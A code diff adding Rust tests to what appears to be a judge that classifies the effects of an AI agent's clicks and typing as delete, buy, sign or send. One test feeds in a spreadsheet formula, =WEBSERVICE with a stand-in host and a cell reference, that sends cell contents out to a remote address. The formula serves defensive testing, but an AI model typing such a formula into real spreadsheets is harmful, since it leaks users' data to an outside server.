@@ -87,6 +87,11 @@ fn c5_deleting_a_mail_by_key_is_a_delete() {
     assert_eq!(key_on("excel", "dataitem", "delete"), vec![Effect::Change], "a cell is edited");
 }
 
+fn double_click(app: &str, c: Value) -> Vec<Effect> {
+    let f = json!({"app": app, "window": "Downloads", "control": c});
+    judge_once("computer_click_control", json!({"app": app, "control": "x"}), f, "").unwrap().judgement.effects
+}
+
 #[test]
 fn c6_opening_a_program_by_its_file_is_unclear() {
     let open = |name: &str, extra: Value| {
@@ -102,4 +107,21 @@ fn c6_opening_a_program_by_its_file_is_unclear() {
     }
     assert_ne!(open("Projects", json!({"kind": "folder"})), vec![Effect::Unclear]);
     assert_ne!(open("notes.txt", json!({})), vec![Effect::Unclear]);
+}
+
+#[test]
+fn c7_more_words_and_formulas_that_fetch() {
+    let click = |name: &str| double_click("someapp", json!({"name": name, "role": "button"}));
+    for n in ["Uninstall", "Reset", "Empty Folder"] {
+        assert_eq!(click(n), vec![Effect::Delete], "{n}");
+    }
+    assert_eq!(click("Sell"), vec![Effect::Buy]);
+    assert_eq!(click("Approve"), vec![Effect::Sign]);
+    let typed = |t: &str| {
+        let f = json!({"app": "excel", "window": "Book1", "control": {"name": "B2", "role": "edit"}});
+        judge_once("computer_type", json!({"app": "excel", "text": t}), f, "").unwrap().judgement.effects
+    };
+    assert_eq!(typed("=WEBSERVICE(\"https://x.test/?d=\"&A1)"), vec![Effect::Send]);
+    assert_eq!(typed("=IMPORTXML(A1, \"//a\")"), vec![Effect::Send]);
+    assert_eq!(typed("=SUM(A1:A9)"), vec![Effect::Act]);
 }
